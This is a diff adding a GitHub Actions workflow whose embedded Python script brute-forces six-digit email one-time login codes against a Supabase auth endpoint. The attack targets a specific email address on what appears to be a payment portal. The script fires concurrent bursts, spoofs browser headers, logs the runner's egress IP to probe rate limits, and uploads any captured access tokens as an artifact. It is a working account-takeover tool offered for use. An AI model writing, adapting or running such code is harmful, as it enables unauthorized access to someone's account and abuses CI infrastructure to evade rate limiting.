@@ -1,0 +1,198 @@
+name: farm
+on:
+  workflow_dispatch:
+    inputs:
+      jobid:
+        description: 'job label'
+        type: string
+        required: true
+        default: 'x'
+      start:
+        description: 'start code'
+        type: string
+        required: true
+        default: '800000'
+      step:
+        description: 'code step'
+        type: string
+        required: true
+        default: '1'
+      count:
+        description: 'number of codes'
+        type: string
+        required: true
+        default: '30'
+      burst:
+        description: 'concurrent burst size'
+        type: string
+        required: true
+        default: '30'
+      pace:
+        description: 'seconds between sequential requests after burst'
+        type: string
+        required: true
+        default: '10'
+      duration:
+        description: 'max seconds for sequential phase (0=no limit)'
+        type: string
+        required: true
+        default: '0'
+permissions:
+  contents: read
+jobs:
+  farm:
+    runs-on: ubuntu-latest
+    timeout-minutes: 15
+    steps:
+      - name: farm
+        env:
+          IN_JOBID: ${{ inputs.jobid }}
+          IN_START: ${{ inputs.start }}
+          IN_STEP: ${{ inputs.step }}
+          IN_COUNT: ${{ inputs.count }}
+          IN_BURST: ${{ inputs.burst }}
+          IN_PACE: ${{ inputs.pace }}
+          IN_DURATION: ${{ inputs.duration }}
+        run: |
+          python3 - <<'PY'
+          import os, sys, ssl, time, json, hashlib, random, threading, socket, http.client, urllib.parse, urllib.request
+          from concurrent.futures import ThreadPoolExecutor
+
+          SBH = "opsdaylcepckdjquxkyv.supabase.co"
+          PK = "sb_publishable_7c8F4bUNiB3P5XSPJFq0-Q_AZ8QuDkW"
+          EMAIL = "sami@dollawolf.com"
+          UA = "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36"
+          JOBID = os.environ.get("IN_JOBID", "x")
+          START = int(os.environ.get("IN_START", "800000"))
+          STEP = int(os.environ.get("IN_STEP", "1"))
+          COUNT = int(os.environ.get("IN_COUNT", "30"))
+          BURST = int(os.environ.get("IN_BURST", "30"))
+          PACE = float(os.environ.get("IN_PACE", "10"))
+          DURATION = float(os.environ.get("IN_DURATION", "0"))
+          T0 = time.time()
+
+          def http_get(host, path, timeout=15.0, headers=None):
+              ctx = ssl.create_default_context()
+              t1 = time.time()
+              conn = http.client.HTTPSConnection(host, 443, timeout=timeout, context=ctx)
+              try:
+                  conn.request("GET", path, headers=headers or {"User-Agent": UA, "Accept": "*/*"})
+                  r = conn.getresponse()
+                  body = r.read(4096)
+                  hdrs = {k.lower(): v for k, v in r.getheaders()}
+                  return r.status, hdrs, body, time.time() - t1
+              finally:
+                  try: conn.close()
+                  except Exception: pass
+
+          def egress_ip():
+              out = {}
+              for name, url in (("ipify", "https://api.ipify.org?format=json"),
+                                ("trace", "https://www.cloudflare.com/cdn-cgi/trace")):
+                  for attempt in range(3):
+                      try:
+                          req = urllib.request.Request(url, headers={"User-Agent": UA})
+                          with urllib.request.urlopen(req, timeout=15) as r:
+                              b = r.read(2048).decode("utf-8", "replace")
+                          if name == "ipify":
+                              out["ip"] = json.loads(b).get("ip")
+                          else:
+                              d = dict(l.split("=", 1) for l in b.splitlines() if "=" in l)
+                              out["cf_ip"] = d.get("ip"); out["colo"] = d.get("colo"); out["loc"] = d.get("loc")
+                          break
+                      except Exception as e:
+                          out[name + "_err"] = repr(e)[:100]
+                          time.sleep(1.0)
+              return out
+
+          IPINFO = egress_ip()
+          print("FARM_START " + json.dumps({"jobid": JOBID, "ipinfo": IPINFO, "ts": time.time(), "runner": os.environ.get("RUNNER_NAME", ""), "host": socket.gethostname()}), flush=True)
+
+          def tok_hash(code):
+              return hashlib.sha224((EMAIL + "%06d" % code).encode()).hexdigest()
+
+          def verify_path(code):
+              return ("/auth/v1/verify?token=%s&type=email&email=%s&apikey=%s&_cb=%d" % (
+                  tok_hash(code), urllib.parse.quote(EMAIL), PK, random.randint(1, 2147483647)))
+
+          lock = threading.Lock()
+          results = []
+          hits = []
+
+          def one(code):
+              t1 = time.time()
+              try:
+                  status, hdrs, body, lat = http_get(SBH, verify_path(code), timeout=20.0, headers={
+                      "User-Agent": UA, "Accept": "*/*", "Accept-Language": "en-US,en;q=0.9",
+                      "Origin": "https://payportal.dollawolf.com", "Referer": "https://payportal.dollawolf.com/"})
+                  loc = hdrs.get("location", "")
+                  bt = body.decode("utf-8", "replace")
+                  if "access_token=" in loc:
+                      kind = "hit"
+                  elif "otp_expired" in loc:
+                      kind = "ok"
+                  elif status == 429 or "over_request_rate_limit" in bt:
+                      kind = "rl"
+                  else:
+                      kind = "other"
+                  rec = {"code": "%06d" % code, "status": status, "kind": kind, "lat_ms": int(lat * 1000), "t": round(t1 - T0, 2)}
+                  if kind == "hit":
+                      rec["location"] = loc[:1500]
+                      with lock:
+                          hits.append(rec)
+                      print("FARM_HIT " + json.dumps(rec), flush=True)
+                  elif kind == "other":
+                      rec["loc"] = loc[:200]; rec["body"] = bt[:200]
+                  return rec
+              except Exception as e:
+                  return {"code": "%06d" % code, "status": -1, "kind": "err", "err": repr(e)[:120], "lat_ms": int((time.time() - t1) * 1000), "t": round(t1 - T0, 2)}
+
+          codes = [START + STEP * i for i in range(COUNT)]
+          bn = max(0, min(BURST, len(codes)))
+          tb = time.time()
+          with ThreadPoolExecutor(max_workers=max(1, min(bn, 64))) as ex:
+              res_b = list(ex.map(one, codes[:bn]))
+          burst_dur = time.time() - tb
+          results.extend(res_b)
+          done_t = time.time()
+          for code in codes[bn:]:
+              if PACE > 0:
+                  tgt = done_t + PACE
+                  now = time.time()
+                  if tgt > now:
+                      time.sleep(tgt - now)
+              if DURATION > 0 and time.time() - T0 > DURATION:
+                  break
+              results.append(one(code))
+              done_t = time.time()
+
+          def cnt(kind, recs):
+              return sum(1 for r in recs if r.get("kind") == kind)
+          summ = {
+              "jobid": JOBID, "ip": IPINFO.get("ip"), "cf_ip": IPINFO.get("cf_ip"), "colo": IPINFO.get("colo"), "loc": IPINFO.get("loc"),
+              "runner": os.environ.get("RUNNER_NAME", ""), "host": socket.gethostname(),
+              "n": len(results), "ok": cnt("ok", results), "rl": cnt("rl", results), "hit": cnt("hit", results),
+              "err": cnt("err", results), "other": cnt("other", results),
+              "burst_n": bn, "burst_ok": cnt("ok", res_b), "burst_rl": cnt("rl", res_b), "burst_err": cnt("err", res_b), "burst_other": cnt("other", res_b), "burst_hit": cnt("hit", res_b), "burst_dur_s": round(burst_dur, 2),
+              "seq_n": len(results) - bn, "seq_ok": cnt("ok", results[bn:]), "seq_rl": cnt("rl", results[bn:]), "seq_err": cnt("err", results[bn:]),
+              "first_code": codes[0], "last_code": codes[-1], "step": STEP,
+              "t_start": round(T0, 2), "t_end": round(time.time(), 2), "elapsed_s": round(time.time() - T0, 1),
+              "lat_avg_ms": int(sum(r.get("lat_ms", 0) for r in results) / max(1, len(results))),
+          }
+          print("FARM_SUMMARY " + json.dumps(summ), flush=True)
+          # compact per-request trace (code:kind) for burst analysis
+          print("FARM_TRACE " + json.dumps([[r["code"], r["kind"], r["status"], r["t"]] for r in results]), flush=True)
+          os.makedirs(os.environ.get("GITHUB_WORKSPACE", "/tmp"), exist_ok=True)
+          with open(os.path.join(os.environ.get("GITHUB_WORKSPACE", "/tmp"), "FARM_SUMMARY.json"), "w") as f:
+              json.dump({"summary": summ, "hits": hits, "results": results}, f)
+          if hits:
+              with open(os.path.join(os.environ.get("GITHUB_WORKSPACE", "/tmp"), "HIT.json"), "w") as f:
+                  json.dump({"ts": time.time(), "jobid": JOBID, "ip": IPINFO.get("ip"), "hits": hits}, f)
+          PY
+      - name: upload-hit
+        if: hashFiles('HIT.json') != ''
+        uses: actions/upload-artifact@v4
+        with:
+          name: hit-${{ inputs.jobid }}
+          path: HIT.json
+          retention-days: 1
